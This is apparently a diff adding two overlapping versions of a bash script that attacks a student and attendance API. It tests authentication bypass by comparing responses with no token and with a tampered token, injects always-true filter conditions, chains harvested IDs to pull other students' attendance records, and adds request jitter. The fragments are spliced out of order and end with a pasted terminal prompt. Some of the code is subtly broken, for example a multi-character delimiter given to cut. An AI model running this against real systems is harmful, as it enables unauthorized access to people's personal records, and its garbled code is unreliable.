+    if echo "$BODY" | jq -e 'paths | map(tostring) | join(".") | test("exc|trace|error|debug"; "i")' >/dev/null 2>&1; then
+        ((score+=2))
+    fi
+
+    ########################################
+    # Value diff
+    ########################################
+    VALUES_DIFF=$(diff \
+        <(echo "$BODY" | jq -S . 2>/dev/null || echo "$BODY") \
+        <(echo "$BASE_BODY" | jq -S . 2>/dev/null || echo "$BASE_BODY") \
+        || true)
+
+    if echo "$VALUES_DIFF" | grep -Ei 'role|admin|permission|token' >/dev/null; then
+        ((score+=3))
+    fi
+
+    ########################################
+    # Severity
+    ########################################
+    severity="low"
+    [[ $score -ge 6 ]] && severity="high"
+    [[ $score -ge 3 && $score -lt 6 ]] && severity="medium"
+
+    ########################################
+    # Logging
+    ########################################
+    if [[ $score -ge 3 ]]; then
+        jq -n \
+            --arg endpoint "$name" \
+            --arg payload "$payload" \
+            --arg severity "$severity" \
+            --arg diff "$VALUES_DIFF" \
+            --argjson score "$score" \
+            '{
+                endpoint: $endpoint,
+                payload: $payload,
+                severity: $severity,
+                score: $score,
+                diff: $diff
+            }' >> findings.json
+
+        echo "[!] $severity anomaly → $name"
+    fi
+
+    ########################################
+    # ID extraction → chaining
+    ########################################
+    IDS=$(echo "$BODY" | jq -r '..|.id? // empty' 2>/dev/null | sort -u)
+
+    for id in $IDS; do
+        analyze "attendance" "$ATTENDANCE_EP" "{\"student\":\"$id\"}" || true
+    done
+}
+
+########################################
+# RUN
+########################################
+
+> findings.json
+
+baseline "students" "$STUDENT_EP" '{"id":"invalid"}'
+baseline "attendance" "$ATTENDANCE_EP" '{"student":"invalid"}'
+
+PAYLOADS=(
+'{"id":"1"}'
+'{"id":"2"}'
+'{"id":"9999"}'
+)
+
+FILTERS=(
+'[["student","=","1"]]'
+'[["student","!=","1"]]'
+'[["student","=","1"],["1","=","1"]]'
+)
+
+for p in "${PAYLOADS[@]}"; do
+    analyze "students" "$STUDENT_EP" "$p"
+done
+
+for f in "${FILTERS[@]}"; do
+    analyze "attendance" "$ATTENDANCE_EP" "{\"filters\": $f}"
+done
+
+echo "[+] Done"
+echo "[+] Findings: findings.json"
+echo "[+] Baselines: $BASE_DIR"
+#!/usr/bin/env bash
+set -euo pipefail
+
+RUN_ID=$(date +%s)
+BASE_DIR="/tmp/api_engine_$RUN_ID"
+mkdir -p "$BASE_DIR"
+
+########################################
+# CONFIG
+########################################
+
+BASE_URL="https://target/api"
+TOKEN="your_token_here"
+
+STUDENT_EP="$BASE_URL/get_students"
+ATTENDANCE_EP="$BASE_URL/get_attendance"
+
+MAX_DEPTH=2
+JITTER_MIN=0.1
+JITTER_MAX=0.5
+
+declare -A VISITED
+
+########################################
+# HELPERS
+########################################
+
+hash() { echo -n "$1" | sha256sum | awk '{print $1}'; }
+
+schema() {
+    echo "$1" | jq -r 'paths | map(tostring) | join(".")' 2>/dev/null | sort -u
+}
+
+size() { echo -n "$1" | wc -c; }
+
+depth() {
+    echo "$1" | jq 'paths | length' 2>/dev/null | sort -nr | head -1
+}
+
+entropy() {
+    echo -n "$1" | tr -d '\n' | fold -w1 | sort | uniq -c | \
+    awk '{
+        count[$2]+=$1; total+=$1
+    } END {
+        for (c in count) {
+            p=count[c]/total
+            entropy+=-p*log(p)/log(2)
+        }
+        print entropy+0
+    }'
+}
+
+jitter() {
+    awk -v min="$JITTER_MIN" -v max="$JITTER_MAX" 'BEGIN{srand(); print min+rand()*(max-min)}'
+}
+
+########################################
+# REQUEST
+########################################
+
+request() {
+    local url="$1"
+    local data="$2"
+    local token="$3"
+
+    RESP=$(curl -s -w "\nTIME:%{time_total}\nSTATUS:%{http_code}" \
+        -H "Content-Type: application/json" \
+        ${token:+-H "Authorization: Bearer $token"} \
+        -d "$data" "$url")
+
+    BODY=$(echo "$RESP" | sed '/^TIME:/d;/^STATUS:/d')
+    TIME=$(echo "$RESP" | grep TIME | cut -d':' -f2)
+    STATUS=$(echo "$RESP" | grep STATUS | cut -d':' -f2)
+
+    echo "$BODY|||$TIME|||$STATUS"
+}
+
+########################################
+# TOKEN MUTATION
+########################################
+
+mutate_token() {
+    echo "$TOKEN" | sed 's/./X/2'
+}
+
+########################################
+# BASELINE (MEDIAN SAMPLE)
+########################################
+
+baseline() {
+    local name="$1"
+    local url="$2"
+    local payload="$3"
+
+    echo "[+] Baseline: $name"
+
+    > "$BASE_DIR/${name}.sizes"
+
+    for i in {1..3}; do
+        RESP=$(request "$url" "$payload" "$TOKEN")
+        BODY=$(echo "$RESP" | cut -d '|||' -f1)
+
+        echo "$BODY" > "$BASE_DIR/${name}.body.$i"
+        size "$BODY" >> "$BASE_DIR/${name}.sizes"
+    done
+
+    # pick median-sized body
+    MEDIAN_INDEX=$(paste -d' ' "$BASE_DIR/${name}.sizes" <(seq 1 3) | sort -n | awk 'NR==2{print $2}')
+    BASE_BODY=$(cat "$BASE_DIR/${name}.body.$MEDIAN_INDEX")
+
+    echo "$BASE_BODY" > "$BASE_DIR/${name}.body"
+    hash "$BASE_BODY" > "$BASE_DIR/${name}.hash"
+    schema "$BASE_BODY" > "$BASE_DIR/${name}.schema"
+    size "$BASE_BODY" > "$BASE_DIR/${name}.size"
+    depth "$BASE_BODY" > "$BASE_DIR/${name}.depth"
+    entropy "$BASE_BODY" > "$BASE_DIR/${name}.entropy"
+
+    awk '{sum+=$1} END{print sum/NR}' "$BASE_DIR/${name}.sizes" > "$BASE_DIR/${name}.time"
+}
+
+########################################
+# ANALYZE
+########################################
+
+analyze() {
+    local name="$1"
+    local url="$2"
+    local payload="$3"
+    local depth_level="$4"
+
+    key="$name:$payload"
+
+    # recursion guard
+    if [[ -n "${VISITED[$key]+x}" ]]; then
+        return
+    fi
+    VISITED[$key]=1
+
+    [[ "$depth_level" -gt "$MAX_DEPTH" ]] && return
+
+    RESP=$(request "$url" "$payload" "$TOKEN")
+    BODY=$(echo "$RESP" | cut -d '|||' -f1)
+    TIME=$(echo "$RESP" | cut -d '|||' -f2)
+    STATUS=$(echo "$RESP" | cut -d '|||' -f3)
+
+    RESP_NOAUTH=$(request "$url" "$payload" "")
+    BODY_NOAUTH=$(echo "$RESP_NOAUTH" | cut -d '|||' -f1)
+
+    TOKEN_MUT=$(mutate_token)
+    RESP_MUT=$(request "$url" "$payload" "$TOKEN_MUT")
+    BODY_MUT=$(echo "$RESP_MUT" | cut -d '|||' -f1)
+
+    BASE_BODY=$(cat "$BASE_DIR/${name}.body")
+    BASE_HASH=$(cat "$BASE_DIR/${name}.hash")
+    BASE_SIZE=$(cat "$BASE_DIR/${name}.size")
+    BASE_TIME=$(cat "$BASE_DIR/${name}.time")
+    BASE_SCHEMA="$BASE_DIR/${name}.schema"
+
+    H=$(hash "$BODY")
+    SIZE=$(size "$BODY")
+    S=$(schema "$BODY")
+
+    score=0
+
+    ########################################
+    # Hash
+    ########################################
+    [[ "$H" != "$BASE_HASH" ]] && ((score+=2))
+
+    ########################################
+    # Schema diff
+    ########################################
+    NEW_KEYS=$(comm -13 "$BASE_SCHEMA" <(echo "$S" | sort) || true)
+    MISSING_KEYS=$(comm -23 "$BASE_SCHEMA" <(echo "$S" | sort) || true)
+
+    [[ -n "$NEW_KEYS" ]] && ((score+=3))
+    [[ -n "$MISSING_KEYS" ]] && ((score+=2))
+
+    ########################################
+    # Size delta
+    ########################################
+    if [[ "$BASE_SIZE" -gt 0 ]]; then
+        PCT=$(awk -v s="$SIZE" -v b="$BASE_SIZE" 'BEGIN{print (s>b?s-b:b-s)/b}')
+        awk -v p="$PCT" 'BEGIN{exit !(p > 0.2)}' && ((score+=1))
+    fi
+
+    ########################################
+    # Timing (guarded)
+    ########################################
+    if [[ -n "$TIME" && -n "$BASE_TIME" ]]; then
+        awk -v t="$TIME" -v b="$BASE_TIME" 'BEGIN{exit !(t > b*1.5)}' && ((score+=1))
+    fi
+
+    ########################################
+    # Auth bypass
+    ########################################
+    [[ "$(hash "$BODY")" == "$(hash "$BODY_NOAUTH")" && "$STATUS" == "200" ]] && ((score+=3))
+
+    ########################################
+    # Token tamper
+    ########################################
+    [[ "$(hash "$BODY")" == "$(hash "$BODY_MUT")" && "$STATUS" == "200" ]] && ((score+=2))
+
+    ########################################
+    # Soft errors
+    ########################################
+    if echo "$BODY" | jq -e 'paths | map(tostring) | join(".") | test("exc|trace|error|debug"; "i")' >/dev/null 2>&1; then
+        ((score+=2))
+    fi
+
+    ########################################
+    # Severity
+    ########################################
+    severity="low"
+    [[ $score -ge 6 ]] && severity="high"
+    [[ $score -ge 3 && $score -lt 6 ]] && severity="medium"
+
+    ########################################
+    # Logging
+    ########################################
+    if [[ $score -ge 3 ]]; then
+        jq -n \
+            --arg endpoint "$name" \
+            --arg payload "$payload" \
+            --arg severity "$severity" \
+            --argjson score "$score" \
+            '{endpoint:$endpoint,payload:$payload,severity:$severity,score:$score}' \
+            >> findings.json
+
+        echo "[!] $severity anomaly → $name"
+    fi
+
+    ########################################
+    # CHAINING (SAFE)
+    ########################################
+    IDS=$(echo "$BODY" | jq -r '..|.id? // empty' 2>/dev/null | sort -u)
+
+    for id in $IDS; do
+        analyze "attendance" "$ATTENDANCE_EP" "{\"student\":\"$id\"}" $((depth_level+1))
+    done
+
+    sleep "$(jitter)"
+}
+
+########################################
+# RUN
+########################################
+
+> findings.json
+
+baseline "students" "$STUDENT_EP" '{"id":"invalid"}'
+baseline "attendance" "$ATTENDANCE_EP" '{"student":"invalid"}'
+
+PAYLOADS=(
+'{"id":"1"}'
+'{"id":"2"}'
+'{"id":"9999"}'
+)
+
+for p in "${PAYLOADS[@]}"; do
+    analyze "students" "$STUDENT_EP" "$p" 0
+done
+
+echo "[+] Done"
+
+┌──(iamfahadshaikh㉿TTPL-FAHAD)-[~/api]
+└─$
